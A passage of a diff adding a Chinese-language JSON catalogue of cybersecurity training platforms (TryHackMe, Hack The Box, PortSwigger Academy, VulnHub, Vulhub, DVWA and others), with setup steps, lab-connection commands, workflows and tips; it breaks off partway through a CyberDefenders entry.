@@ -1,0 +1,4810 @@
+{
+  "platforms": [
+    {
+      "id": "tryhackme",
+      "name": "TryHackMe",
+      "url": "https://tryhackme.com",
+      "icon": "si:tryhackme",
+      "kind": "guided labs",
+      "level": "beginner-intermediate",
+      "pricing": "提供免费房间；订阅会员可解锁 AttackBox、完整学习路径及高级房间。",
+      "summary": "以浏览器交互为核心的引导式实验平台，按“房间”与结构化学习路径组织内容。内置浏览器端类 Kali 攻击机 AttackBox，本地零配置即可开练，非常适合在进阶高难度靶场前夯实基础。",
+      "best_for": [
+        "web",
+        "active-directory",
+        "linux-privesc",
+        "windows-privesc",
+        "network",
+        "forensics"
+      ],
+      "getting_started": [
+        {
+          "title": "注册账号",
+          "detail": "完成注册并验证邮箱。免费版已覆盖大量入门房间；使用 AttackBox 及多数完整路径需订阅会员。"
+        },
+        {
+          "title": "选择环境：AttackBox 或本地虚拟机",
+          "detail": "点击“Start AttackBox”直接启用浏览器内置 Kali，或通过 OpenVPN 接入自有设备，以获得更低延迟与顺手的本地工具链。"
+        },
+        {
+          "title": "下载 VPN 配置文件",
+          "detail": "进入 Access 页面，选择就近区域节点并下载 .ovpn 配置文件。"
+        },
+        {
+          "title": "连接 VPN",
+          "detail": "加载配置文件启动 OpenVPN，随后确认 tun 网卡已建立且已获取 TryHackMe 分配的 10.x 地址。",
+          "command": "sudo openvpn ~/Downloads/<user>.ovpn"
+        },
+        {
+          "title": "验证网络连通性",
+          "detail": "确认 tun0 网卡正常在线，且能连通房间页面给出的目标 IP。",
+          "command": "ip a show tun0 && ping -c2 <target-ip>"
+        },
+        {
+          "title": "部署房间靶机",
+          "detail": "在房间页面点击“Start Machine”，等待目标 IP 生成后，按任务题目逐步推进。"
+        },
+        {
+          "title": "提交 Flag",
+          "detail": "在各任务下方的答题框填入答案或 Flag，验证通过即可解锁下一任务并获得积分。"
+        }
+      ],
+      "workflow": [
+        "通读房间简介，明确测试范围与目标 IP。",
+        "接触 Web 内容之前，先用 Nmap 做全端口服务枚举。",
+        "将任务问题当作检查清单——每道题通常对应一步枚举或漏洞利用操作。",
+        "务必先独立尝试再看房间提示；不少房间需要答对当前步骤才能解锁后续内容。",
+        "从目标文件系统获取用户级与 root/SYSTEM 级 Flag 并提交。",
+        "边做边整理笔记，把每个房间沉淀为可复用的速查手册。"
+      ],
+      "tips": [
+        "上手后尽量切回本地虚拟机：AttackBox 不仅有时长限制，网络延迟也偏高。",
+        "若经 VPN 扫描时结果为空或速度极慢，请调低扫描时序与重传次数，并确认扫描的是 10.x 目标而非自己的 tun 网卡 IP。",
+        "靶机设有自动重置倒计时；若漏洞利用失败导致靶机状态异常，可及时续时或重新部署。",
+        "想端到端系统掌握某一方向时，跟着学习路径（如 Jr Penetration Tester、CompTIA PenTest+）推进比零散挑房间更连贯。"
+      ],
+      "paths": [
+        {
+          "name": "Jr Penetration Tester（初级渗透测试工程师）",
+          "url": "https://tryhackme.com/path/outline/jrpenetrationtester",
+          "covers": [
+            "web",
+            "network",
+            "privesc",
+            "linux-privesc"
+          ]
+        },
+        {
+          "name": "Offensive Pentesting（进攻性渗透测试）",
+          "url": "https://tryhackme.com/path/outline/pentesting",
+          "covers": [
+            "active-directory",
+            "web",
+            "windows-privesc",
+            "linux-privesc"
+          ]
+        },
+        {
+          "name": "Web Fundamentals（Web 安全基础）",
+          "url": "https://tryhackme.com/path/outline/web",
+          "covers": [
+            "web",
+            "sqli",
+            "xss"
+          ]
+        },
+        {
+          "name": "Cyber Defense（网络安全防御）",
+          "url": "https://tryhackme.com/path/outline/blueteam",
+          "covers": [
+            "forensics",
+            "network"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "hackthebox",
+      "name": "Hack The Box (Labs)",
+      "url": "https://www.hackthebox.com",
+      "icon": "si:hackthebox",
+      "kind": "practice range",
+      "level": "intermediate-advanced",
+      "pricing": "免费版提供轮换的现役（Active）与退役（Retired）靶机；VIP / VIP+ 订阅可解锁全部退役靶机库及官方 Write-up。",
+      "summary": "进攻性实战演练的标杆靶场：提供从 Easy 到 Insane 难度不等、无步骤引导的高拟真靶机，以及还原完整企业内网的 Pro Labs。VIP 会员可查阅退役靶机的官方 Write-up。",
+      "best_for": [
+        "active-directory",
+        "web",
+        "windows-privesc",
+        "linux-privesc",
+        "network",
+        "pwn"
+      ],
+      "getting_started": [
+        {
+          "title": "注册账号并选择区域节点",
+          "detail": "创建账号后，挑选距离自己最近的实验服务器（EU / US）以降低延迟。"
+        },
+        {
+          "title": "选择 Pwnbox 或 VPN 接入",
+          "detail": "Pwnbox 是浏览器端 Parrot OS 实例（免费版限时长）；若需完全掌控环境与工具，建议改用靶场 VPN 配置包。"
+        },
+        {
+          "title": "下载 VPN 配置包",
+          "detail": "在 Labs 的“Connection”面板中选中已分配的服务器，下载对应的 .ovpn 文件。"
+        },
+        {
+          "title": "连接并验证状态",
+          "detail": "启动 OpenVPN 后，确认本地 tun 网卡已建立，且控制台显示你的主机处于已连接状态。",
+          "command": "sudo openvpn ~/Downloads/lab_<user>.ovpn && ip a show tun0"
+        },
+        {
+          "title": "启动靶机",
+          "detail": "在现役或退役靶机页面点击“Spawn”/“Join”，获取目标 IP。"
+        },
+        {
+          "title": "提交 Flag",
+          "detail": "每台靶机均包含 user.txt 与 root.txt 两枚 Flag，将对应哈希粘贴至提交框即可得分。仅现役靶机计入段位排名，退役靶机不计入。"
+        }
+      ],
+      "workflow": [
+        "先做全量 TCP 端口扫描，再针对开放端口开展服务与版本探测。",
+        "在盲目搜寻 EXP 之前，先深入枚举各项服务（Web 虚拟主机、SMB 共享、SNMP、LDAP 等）。",
+        "以低权限用户拿下初始落脚点，读取 user.txt。",
+        "开展提权枚举（LinPEAS / WinPEAS 配合手工排查），最终拿下 root / SYSTEM 权限。",
+        "获取 root.txt；若处于学习阶段，可对照退役靶机的官方 Write-up 复盘思路。",
+        "为每台靶机单独留档，完整记录收集到的凭据、哈希与路径，方便内网横向移动与后续复盘。"
+      ],
+      "tips": [
+        "切勿对照他人 Write-up 去提交现役靶机的 Flag；仅在追求排名积分时主攻现役靶机。",
+        "若整个网段均无法连通，多半是 VPN 配置包与靶机所在服务器区域不匹配，重新下载对应节点的配置包即可。",
+        "不少域渗透（AD）靶机需要将多处微小配置缺陷串联利用——别靠盲猜，先将域内信息全部导入 BloodHound 梳理攻击路径。",
+        "重置靶机会清空已获取的立足点；触发重置前务必先稳定 Shell，并在本地备份笔记与凭据。"
+      ],
+      "paths": [
+        {
+          "name": "Starting Point（新手起步）",
+          "url": "https://app.hackthebox.com/starting-point",
+          "covers": [
+            "web",
+            "network",
+            "linux-privesc"
+          ]
+        },
+        {
+          "name": "Pro Labs（企业内网实战：Dante、Zephyr 等）",
+          "url": "https://www.hackthebox.com/hacker/pro-labs",
+          "covers": [
+            "active-directory",
+            "windows-privesc",
+            "network"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "hackthebox-academy",
+      "name": "Hack The Box Academy",
+      "url": "https://academy.hackthebox.com",
+      "icon": "si:hackthebox",
+      "kind": "guided labs",
+      "level": "all levels",
+      "pricing": "部分模块免费；多数模块需消耗通过订阅（学生版 / 年度版）购买的“Cubes”。学习路径直接对应 HTB 官方认证（CPTS、CBBH、CDSA）。",
+      "summary": "“理论讲解 + 实操考核”双轨并行的模块化课程，学完知识点即刻进入计分实验环境。作为 HTB 官方认证（CPTS、CBBH）的核心教材，体系化程度远高于 HTB Labs 自由靶机。",
+      "best_for": [
+        "web",
+        "active-directory",
+        "linux-privesc",
+        "windows-privesc",
+        "network"
+      ],
+      "getting_started": [
+        {
+          "title": "注册 Academy 独立账号",
+          "detail": "Academy 采用独立登录体系，与 HTB Labs 主站账号不互通。"
+        },
+        {
+          "title": "选择岗位学习路径",
+          "detail": "建议从岗位路径（如 Penetration Tester）起步而非零散选修模块，确保前置知识衔接得当。"
+        },
+        {
+          "title": "启动模块目标环境",
+          "detail": "在模块内点击“Start Instance”拉起靶机；若不使用本地虚拟机，也可同步开启 Pwnbox。"
+        },
+        {
+          "title": "完成小节考核题",
+          "detail": "每节末尾均设有实战问答题，需对目标应用刚学的技术才能得出答案；答对后自动记录进度。"
+        }
+      ],
+      "workflow": [
+        "精读小节内容，照着示例命令在目标实例上亲手执行一遍。",
+        "先尝试解答小节末尾题目，再继续往后翻阅。",
+        "换用不同变体反复演练同一技术，练出肌肉记忆，而不只是为了过题。",
+        "把模块末尾的技能综合评估（Skills Assessment）当作无提示的迷你靶机独立通关。"
+      ],
+      "tips": [
+        "Penetration Tester 路径即为 CPTS 认证大纲，完整通关就是最对口的备考方案。",
+        "启动目标实例会消耗 Cubes，建议合理规划学习时段，避免实例空转浪费。",
+        "使用本地虚拟机通过模块 VPN 接入，可在不同模块间统一沉淀个人笔记与工具链。"
+      ],
+      "paths": [
+        {
+          "name": "Penetration Tester（CPTS 认证备考路径）",
+          "url": "https://academy.hackthebox.com/path/preview/penetration-tester",
+          "covers": [
+            "active-directory",
+            "web",
+            "linux-privesc",
+            "windows-privesc"
+          ]
+        },
+        {
+          "name": "Bug Bounty Hunter（CBBH 认证备考路径）",
+          "url": "https://academy.hackthebox.com/path/preview/bug-bounty-hunter",
+          "covers": [
+            "web",
+            "sqli",
+            "xss",
+            "ssrf"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "root-me",
+      "name": "Root-Me",
+      "url": "https://www.root-me.org",
+      "icon": "si:rootme",
+      "kind": "wargame",
+      "level": "all levels",
+      "pricing": "免费；部分题目可选购专属虚拟环境访问权限。",
+      "summary": "历史悠久、题量庞大的英法双语挑战平台，按方向细分（Web、密码学、逆向破解、取证、网络、拟真场景）。数千道按分值分级的精炼小赛题，极适合针对单一技能做高强度专项打磨。",
+      "best_for": [
+        "web",
+        "crypto",
+        "reverse",
+        "forensics",
+        "network",
+        "sqli"
+      ],
+      "getting_started": [
+        {
+          "title": "注册账号",
+          "detail": "注册免费账号以记录解题进度与积分。"
+        },
+        {
+          "title": "选择赛道方向",
+          "detail": "题目按方向归类（Web-Server、Web-Client、Cryptanalysis、Cracking、Forensic、Network、App-System、App-Script、Programming、Realist）。"
+        },
+        {
+          "title": "阅读题目说明",
+          "detail": "多数题目会提供目标 URL 或可下载文件，并要求找出用于验证的密码或 Flag。"
+        },
+        {
+          "title": "提交验证密码",
+          "detail": "找到隐藏的密码或 Flag 后在题目页提交，即可得分并解锁更高难度。"
+        }
+      ],
+      "workflow": [
+        "选定单一方向从低难度起步循序爬坡，高分题往往默认你已掌握前序技巧。",
+        "Web 类题目直接挂上代理对目标环境进行抓包分析。",
+        "逆向与破解类题目将二进制文件下载至本地分析。",
+        "务必先独立尝试，再查阅对应题目的讨论区与分语种题解。"
+      ],
+      "tips": [
+        "站内题面支持英法双语，若某道题的表述存在歧义，切换界面语言往往能看明白。",
+        "部分 App/System 题目需通过专属 SSH 跳板机进入，动手前务必细读连接参数。",
+        "题目分值按解出率动态加权，冲榜时攻克冷门高难题目收益更高。"
+      ],
+      "paths": [
+        {
+          "name": "Web - Server 服务端挑战",
+          "url": "https://www.root-me.org/en/Challenges/Web-Server/",
+          "covers": [
+            "web",
+            "sqli",
+            "path-traversal",
+            "file-upload"
+          ]
+        },
+        {
+          "name": "Cryptanalysis 密码分析挑战",
+          "url": "https://www.root-me.org/en/Challenges/Cryptanalysis/",
+          "covers": [
+            "crypto",
+            "weak-crypto"
+          ]
+        },
+        {
+          "name": "Cracking 逆向破解挑战",
+          "url": "https://www.root-me.org/en/Challenges/Cracking/",
+          "covers": [
+            "reverse"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "portswigger-academy",
+      "name": "PortSwigger Web Security Academy",
+      "url": "https://portswigger.net/web-security",
+      "icon": "si:portswigger",
+      "kind": "guided labs",
+      "level": "all levels",
+      "pricing": "全部免费（含所有在线实验），由 Burp Suite 官方团队打造。",
+      "summary": "业界公认的免费 Web 安全权威教程：按漏洞类型提供凝练精准的原理剖析，并配套难度层层递进的交互式实验。与 Burp Suite 深度契合，同时也是 BSCP（Burp Suite Certified Practitioner）认证的官方学习基石。",
+      "best_for": [
+        "web",
+        "sqli",
+        "xss",
+        "ssrf",
+        "xxe",
+        "csrf",
+        "ssti",
+        "deserialization",
+        "request-smuggling",
+        "auth-bypass",
+        "idor"
+      ],
+      "getting_started": [
+        {
+          "title": "注册免费账号",
+          "detail": "仅用于记录实验通关进度，全部课程与实验完全免费。"
+        },
+        {
+          "title": "配置 Burp Suite",
+          "detail": "安装 Burp Suite（社区版即可覆盖绝大多数实验），配置好浏览器代理以便拦截并观察实验流量。"
+        },
+        {
+          "title": "选定专题并点击“Access the lab”",
+          "detail": "每个实验都会动态分配独立实例 URL，页面顶部横幅清晰标明了通关条件。"
+        },
+        {
+          "title": "实操通关与自动判题",
+          "detail": "实验后台会自动检测通关条件（如窃取 Cookie、删除指定用户）并切换为“Solved”，无需手动粘贴 Flag。"
+        }
+      ],
+      "workflow": [
+        "先通读专题原理页，再明确具体实验的攻击目标。",
+        "将全部流量导入 Burp 代理，借助 HTTP History 梳理站点接口与交互逻辑。",
+        "在动用 Intruder 或自动化工具之前，先纯手工复现该类漏洞。",
+        "用 Repeater 反复打磨 Payload；遇到客户端漏洞时，善用实验内置的“Victim”受害者模拟功能。",
+        "确认出现通关横幅后，对照官方解法复盘技术细节与更优路径。"
+      ],
+      "tips": [
+        "Apprentice（入门）级重在掌握核心漏洞模式；Practitioner（实战）与 Expert（专家）级则引入 WAF、过滤规则及漏洞链等真实对抗阻力。",
+        "“Mystery lab challenge”（盲盒实验）不预先告知漏洞类型，专练黑盒漏洞识别能力，是绝佳的考前模拟。",
+        "若系统级代理或证书配置过于繁琐，直接使用 Burp 内置浏览器最省心。"
+      ],
+      "paths": [
+        {
+          "name": "全部漏洞专题（SQLi、XSS、SSRF 等）",
+          "url": "https://portswigger.net/web-security/all-topics",
+          "covers": [
+            "sqli",
+            "xss",
+            "ssrf",
+            "xxe",
+            "csrf",
+            "ssti",
+            "deserialization"
+          ]
+        },
+        {
+          "name": "全部在线实验",
+          "url": "https://portswigger.net/web-security/all-labs",
+          "covers": [
+            "web",
+            "auth-bypass",
+            "idor",
+            "request-smuggling"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "overthewire",
+      "name": "OverTheWire",
+      "url": "https://overthewire.org/wargames/",
+      "icon": "lucide:square-terminal",
+      "kind": "wargame",
+      "level": "beginner-intermediate",
+      "pricing": "免费。",
+      "summary": "经典的 SSH 闯关式 Wargame 平台。Bandit 专攻 Linux 与 Shell 基本功，后续关卡（Natas、Leviathan、Narnia、Behemoth）逐步切入 Web 安全与二进制漏洞利用，是打牢命令行素养的不二起点。",
+      "best_for": [
+        "linux-privesc",
+        "web",
+        "pwn",
+        "reverse",
+        "crypto"
+      ],
+      "getting_started": [
+        {
+          "title": "挑选关卡系列",
+          "detail": "Linux 入门首选 Bandit；Web 方向选 Natas；二进制漏洞利用则从 Narnia / Behemoth 起步。"
+        },
+        {
+          "title": "通过 SSH 登录当前关卡",
+          "detail": "每一关都对应一个独立的 SSH 用户，主机地址与端口详见对应关卡主页。",
+          "command": "ssh bandit0@bandit.labs.overthewire.org -p 2220"
+        },
+        {
+          "title": "寻找下一关密码",
+          "detail": "第 N+1 关的登录密码就藏在第 N 关可触达的某处，仔细阅读当前关卡目标即可定位线索。"
+        },
+        {
+          "title": "逐关推进",
+          "detail": "用找到的密码登录下一关用户，如此循环推进。"
+        }
+      ],
+      "workflow": [
+        "阅读当前关卡页面，明确目标与允许使用的技术。",
+        "枚举当前家目录及题面暗示的相关文件。",
+        "每关通常聚焦一个新知识点（管道、find、SUID、定时任务 cron 等），逐个吃透。",
+        "平台不设服务端计分板，务必自行妥善保存每一关的密码。"
+      ],
+      "tips": [
+        "Natas 的密码多藏在页面 HTML 源码或服务端响应中，养成查看源码与检查响应头的习惯。",
+        "Narnia 与 Behemoth 均为 32 位环境；本地调试时可临时关闭 ASLR 帮助理解原理，但远端服务器环境是固定的。",
+        "服务器 SSH 主机密钥极少变动，一旦弹出密钥不匹配警告，多半是输错了主机名或端口号。"
+      ],
+      "paths": [
+        {
+          "name": "Bandit（Linux 基础）",
+          "url": "https://overthewire.org/wargames/bandit/",
+          "covers": [
+            "linux-privesc"
+          ]
+        },
+        {
+          "name": "Natas（Web 安全）",
+          "url": "https://overthewire.org/wargames/natas/",
+          "covers": [
+            "web",
+            "auth-bypass"
+          ]
+        },
+        {
+          "name": "Narnia（二进制漏洞利用）",
+          "url": "https://overthewire.org/wargames/narnia/",
+          "covers": [
+            "pwn",
+            "buffer-overflow"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "picoctf",
+      "name": "picoCTF",
+      "url": "https://picoctf.org",
+      "icon": "lucide:flag",
+      "kind": "ctf platform",
+      "level": "beginner",
+      "pricing": "免费；由卡内基梅隆大学（Carnegie Mellon University）运营。",
+      "summary": "面向初学者的知名 CTF 平台，除年度正式赛事外还常设永久练习场（picoGym）。赛题覆盖 Web、密码学、逆向、取证、Pwn 与通用技能，入门曲线平缓友好。",
+      "best_for": [
+        "web",
+        "crypto",
+        "reverse",
+        "forensics",
+        "pwn",
+        "misc"
+      ],
+      "getting_started": [
+        {
+          "title": "注册账号",
+          "detail": "在 picoctf.org 注册账号，即可访问 picoGym 练习场及各类官方赛事。"
+        },
+        {
+          "title": "进入 picoGym",
+          "detail": "练习场收录了全部历届退役赛题，支持按方向与难度灵活筛选。"
+        },
+        {
+          "title": "启动题目资源",
+          "detail": "部分题目会提供内置 Webshell 或按需拉起的靶机实例与端口，另一些则直接提供附件下载。"
+        },
+        {
+          "title": "提交 Flag",
+          "detail": "Flag 统一采用 picoCTF{...} 格式，找到后粘贴至题目页面提交即可。"
+        }
+      ],
+      "workflow": [
+        "在 picoGym 中按方向筛选题目，一次专注打磨一项核心技能。",
+        "将题目附件统一下载到独立的隔离工作目录中分析。",
+        "本地缺少工具链时，可直接借助平台自带的 Webshell 开展排查。",
+        "真正陷入僵局时不妨点开提示——练习场中查看提示不扣分。"
+      ],
+      "tips": [
+        "picoGym 是人生第一场 CTF 练手的绝佳选择，平台标注的难度分级相当靠谱。",
+        "提交时务必完整保留 picoCTF{} 外层包裹，截断或不完整的 Flag 无法通过校验。",
+        "年度正赛为限时组队制；picoGym 则面向个人永久开放。"
+      ],
+      "paths": [
+        {
+          "name": "picoGym 常驻练习题库",
+          "url": "https://play.picoctf.org/practice",
+          "covers": [
+            "web",
+            "crypto",
+            "reverse",
+            "forensics",
+            "pwn"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "pentesterlab",
+      "name": "PentesterLab",
+      "url": "https://pentesterlab.com",
+      "icon": "lucide:flask-conical",
+      "kind": "guided labs",
+      "level": "intermediate-advanced",
+      "pricing": "提供少量免费练习；订阅 PentesterLab PRO 可解锁全部题库与徽章体系。",
+      "summary": "聚焦单一漏洞类型的深度 Web 实战练习，围绕真实 CVE 与经典缺陷模式（JWT、反序列化、SQL 注入、认证绕过等）精心设计，在漏洞利用底层机制与令牌/密码学缺陷剖析上尤为见长。",
+      "best_for": [
+        "web",
+        "sqli",
+        "deserialization",
+        "auth-bypass",
+        "weak-crypto",
+        "code-injection"
+      ],
+      "getting_started": [
+        {
+          "title": "注册账号",
+          "detail": "注册账号即可体验部分入门免费题，完整题库需开通 PRO 订阅。"
+        },
+        {
+          "title": "选定徽章主题赛道",
+          "detail": "练习按徽章（如 Essential、Serialize、White 等）归类，每个徽章围绕特定专题层层深入。"
+        },
+        {
+          "title": "使用在线实验或本地 ISO",
+          "detail": "多数题目可直接在浏览器运行，部分练习提供可引导的 ISO / 虚拟机镜像供本地搭建。"
+        },
+        {
+          "title": "达成利用目标",
+          "detail": "每道题均设定了明确的漏洞利用目标，验证通过即可累计进度并赢取徽章。"
+        }
+      ],
+      "workflow": [
+        "动手前先通读该练习背后的 CVE 背景与原理解析。",
+        "纯手工复现漏洞以吃透底层利用原语，切忌无脑照搬现成 Payload。",
+        "将发现的原语串联至既定危害目标（RCE、认证绕过、敏感数据窃取等）。",
+        "集中攻克整套徽章，彻底吃透一类漏洞后再切换下一主题。"
+      ],
+      "tips": [
+        "其 JWT / Token 与反序列化专题在全网都堪称教科书级剖析。",
+        "题目切口刻意收窄，请将其定位为底层利用机制专项训练，而非全流程渗透演练。",
+        "通关获得的技能徽章非常适合作履历或作品集的专项能力背书。"
+      ],
+      "paths": [
+        {
+          "name": "按徽章分类的实战练习",
+          "url": "https://pentesterlab.com/exercises",
+          "covers": [
+            "web",
+            "sqli",
+            "deserialization",
+            "auth-bypass"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "vulnhub",
+      "name": "VulnHub",
+      "url": "https://www.vulnhub.com",
+      "icon": "lucide:box",
+      "kind": "vulnerable app",
+      "level": "all levels",
+      "pricing": "免费。",
+      "summary": "专为本地运行打造的可下载漏洞虚拟机镜像库。无需注册账号、没有时长限制，非常适合离线开展 Boot-to-Root（从开机到提权拿 root）演练以及搭建隔离的家庭实验环境。",
+      "best_for": [
+        "linux-privesc",
+        "windows-privesc",
+        "web",
+        "network",
+        "privesc"
+      ],
+      "getting_started": [
+        {
+          "title": "挑选靶机镜像",
+          "detail": "按名称或系列浏览，结合社区评价确认难度与预期目标（通常为 Boot-to-Root）。"
+        },
+        {
+          "title": "下载并校验镜像",
+          "detail": "下载 OVA / VMDK 镜像文件，导入前务必核对官方给出的校验和。"
+        },
+        {
+          "title": "导入本地虚拟化软件",
+          "detail": "导入 VirtualBox 或 VMware，并将网卡设为 Host-Only（仅主机）或隔离 NAT 模式；严禁将漏洞靶机桥接到局域网。"
+        },
+        {
+          "title": "探测靶机 IP",
+          "detail": "在仅主机网段内扫描发现靶机地址，随后即可展开信息枚举。",
+          "command": "sudo nmap -sn 192.168.56.0/24"
+        },
+        {
+          "title": "夺取通关凭证",
+          "detail": "目标通常为靶机本地的 proof.txt 或 root Flag 文件；平台无在线判题，可对照社区 Write-up 自检核验。"
+        }
+      ],
+      "workflow": [
+        "确保攻击机与目标靶机位于同一隔离的 Host-Only 网段。",
+        "先做存活主机发现，再对目标实施全端口与服务版本扫描。",
+        "深入枚举服务、拿下初始落脚点，最终提权至 root 或 Administrator。",
+        "整理完整渗透复现报告，并与镜像页面附带的社区 Write-up 交叉对照。"
+      ],
+      "tips": [
+        "部分老旧靶机通过 DHCP 拿到的 IP 与公开 Write-up 不一致，务必重新扫描定位，切勿轻信写死的地址。",
+        "漏洞靶机必须与互联网及真实内网严格隔离——只允许挂在 Host-Only 或独立虚拟交换机上。",
+        "VulnHub 上有大量贴近 OSCP 风格的靶机，社区整理的“OSCP-like”清单是极具价值的备考题单。"
+      ],
+      "paths": [
+        {
+          "name": "浏览全部靶机镜像",
+          "url": "https://www.vulnhub.com/",
+          "covers": [
+            "linux-privesc",
+            "web",
+            "privesc"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "vulhub",
+      "name": "Vulhub",
+      "url": "https://vulhub.org",
+      "icon": "si:docker",
+      "kind": "vulnerable app",
+      "level": "intermediate-advanced",
+      "pricing": "免费开源。",
+      "summary": "预构建的 docker-compose 环境库，精准复现真实软件中的特定 CVE（Struts、WebLogic、Confluence、Log4Shell 等）。是在可控、用完即毁的容器中快速研习已知 CVE 漏洞利用的最佳捷径。",
+      "best_for": [
+        "web",
+        "rce",
+        "deserialization",
+        "command-injection",
+        "supply-chain",
+        "cms"
+      ],
+      "getting_started": [
+        {
+          "title": "安装 Docker 与 Compose",
+          "detail": "确保本机已安装可用的 Docker 引擎及 Compose 插件。",
+          "command": "sudo pacman -S docker docker-compose && sudo systemctl enable --now docker"
+        },
+        {
+          "title": "克隆项目仓库",
+          "detail": "拉取完整的漏洞环境集合到本地。",
+          "command": "git clone https://github.com/vulhub/vulhub"
+        },
+        {
+          "title": "进入目标 CVE 目录",
+          "detail": "每个漏洞应用及版本各自独立成目录，并附带详细说明漏洞成因的 README。",
+          "command": "cd vulhub/<app>/<CVE>"
+        },
+        {
+          "title": "一键拉起环境",
+          "detail": "在后台启动对应的漏洞服务栈。",
+          "command": "docker compose up -d"
+        },
+        {
+          "title": "面向本地开展漏洞复现",
+          "detail": "参照目录内 README 操作，靶标服务会映射至本地端口（如 127.0.0.1:8080）。"
+        },
+        {
+          "title": "销毁实验环境",
+          "detail": "复现完毕务必彻底销毁容器及数据卷，切勿让高危漏洞服务长期滞留运行。",
+          "command": "docker compose down -v"
+        }
+      ],
+      "workflow": [
+        "先读对应 CVE 目录的 README，明确受影响版本与精准的 PoC 验证方式。",
+        "拉起容器栈，确认服务已在映射端口正常响应。",
+        "发出文档中的利用请求后，尝试微调参数与变体，真正吃透漏洞根因。",
+        "查看容器日志与文件系统，观察攻击落地的具体痕迹，最后及时清理销毁环境。"
+      ],
+      "tips": [
+        "这些容器天生带洞，务必仅在隔离宿主机上运行，严禁暴露在公网网卡上。",
+        "不同环境的映射端口各不相同，扫描或发包前请先查看 compose 配置文件确认端口。",
+        "建议配合 CVEDeck 条目联动使用：读完漏洞公告后顺手在 Vulhub 里跑通复现，把理解落到实处。"
+      ],
+      "paths": [
+        {
+          "name": "漏洞环境总索引",
+          "url": "https://github.com/vulhub/vulhub",
+          "covers": [
+            "rce",
+            "deserialization",
+            "command-injection",
+            "web"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "juice-shop",
+      "name": "OWASP Juice Shop",
+      "url": "https://owasp.org/www-project-juice-shop/",
+      "icon": "si:owasp",
+      "kind": "vulnerable app",
+      "level": "beginner-intermediate",
+      "pricing": "免费开源。",
+      "summary": "一款采用现代前后端分离架构的故意带洞 JavaScript 单页商城应用，全面覆盖 OWASP Top 10 及更多实战漏洞类型。支持本地自建，内置计分板与阶梯式提示系统，天然兼作个人 CTF 靶场。",
+      "best_for": [
+        "web",
+        "sqli",
+        "xss",
+        "idor",
+        "auth-bypass",
+        "ssrf",
+        "xxe"
+      ],
+      "getting_started": [
+        {
+          "title": "本地启动靶场",
+          "detail": "用 Docker 运行最为省事，启动后服务默认监听本地 3000 端口。",
+          "command": "docker run --rm -p 3000:3000 bkimminich/juice-shop"
+        },
+        {
+          "title": "访问商城站点",
+          "detail": "在浏览器打开 http://localhost:3000，先像普通访客一样完整逛一遍业务功能。"
+        },
+        {
+          "title": "寻找隐藏计分板",
+          "detail": "内置的隐藏计分板记录了所有挑战进度——亲手把它挖出来本身就是第一道挑战题。"
+        },
+        {
+          "title": "逐一攻克挑战",
+          "detail": "成功触发某项漏洞利用（如完成一次注入）后，计分板会自动判定通关，无需手动输入 Flag。"
+        }
+      ],
+      "workflow": [
+        "通过 Burp 或 ZAP 代理整个单页应用（SPA），摸清前端背后的 REST API 调用逻辑。",
+        "梳理全部接口端点后，按 OWASP 漏洞分类逐一攻坚。",
+        "遇到卡点时再按需开启分级提示（先看文字、再看代码、最后看视频）。",
+        "紧盯计分板进度，向包括六星高难挑战在内的 100% 通关发起冲击。"
+      ],
+      "tips": [
+        "核心业务逻辑大量暴露在前端 JS 以及 /api、/rest 接口中——务必细读打包后的前端脚本。",
+        "平台支持开启挑战完成通知，建议打开以便实时确认漏洞是否触发成功。",
+        "与 OWASP Top 10 几乎一一对应，极适合作为 Web 安全教学与入门实战演练场。"
+      ],
+      "paths": [
+        {
+          "name": "项目主页与官方配套指南",
+          "url": "https://owasp.org/www-project-juice-shop/",
+          "covers": [
+            "web",
+            "sqli",
+            "xss",
+            "idor",
+            "auth-bypass"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "dvwa",
+      "name": "DVWA",
+      "url": "https://github.com/digininja/DVWA",
+      "icon": "lucide:bug",
+      "kind": "vulnerable app",
+      "level": "beginner",
+      "pricing": "免费开源。",
+      "summary": "Damn Vulnerable Web Application：轻量级 PHP + MySQL 漏洞演练应用，囊括 SQL 注入、XSS、命令注入、文件上传等经典漏洞，且每个模块均支持四档安全级别切换，是 Web 安全入门教学的经典标杆。",
+      "best_for": [
+        "web",
+        "sqli",
+        "xss",
+        "command-injection",
+        "file-upload",
+        "csrf"
+      ],
+      "getting_started": [
+        {
+          "title": "一键部署靶场",
+          "detail": "通过 Docker 可最快完成部署，应用运行在容器的 80 端口上。",
+          "command": "docker run --rm -it -p 8080:80 ghcr.io/digininja/dvwa"
+        },
+        {
+          "title": "初始化数据库",
+          "detail": "访问页面后用默认凭据 admin / password 登录，在初始化页点击“Create / Reset Database”建库。"
+        },
+        {
+          "title": "设置安全防护等级",
+          "detail": "在 DVWA Security 菜单中切换 Low / Medium / High / Impossible 四档等级，全局控制各模块防护强度。"
+        },
+        {
+          "title": "逐模块实操演练",
+          "detail": "左侧菜单每一项对应一类经典漏洞；不设传统计分板，核心收获在于横向对比不同安全等级下的绕过手法。"
+        }
+      ],
+      "workflow": [
+        "每个模块先在 Low 级别摸清原始漏洞形态，再到 Medium / High 级别演练如何绕过不彻底的修复方案。",
+        "善用“View Source”按钮，逐级对比存在缺陷与经过加固的后端源码差异。",
+        "把 Impossible 级别的代码当作安全编码样板，学习规范的修复写法。",
+        "通过代理拦截请求，便于重放和篡改 Payload。"
+      ],
+      "tips": [
+        "Impossible 级别特意采用安全实现，专门用来对照学习正确的漏洞修复方案。",
+        "DVWA 本就为极易被攻破而设计，务必严格限定在本地回环或隔离环境内运行。",
+        "每练完一个模块，建议搭配 PortSwigger 对应专题做理论深化与实战拓展。"
+      ],
+      "paths": [
+        {
+          "name": "DVWA 官方代码仓库",
+          "url": "https://github.com/digininja/DVWA",
+          "covers": [
+            "sqli",
+            "xss",
+            "command-injection",
+            "file-upload"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "cyberdefenders",
+      "name": "CyberDefenders",
+      "url": "https://cyberdefenders.org",
+      "icon": "si:cyberdefenders",
+      "kind": "practice range",
+      "level": "intermediate-advanced",
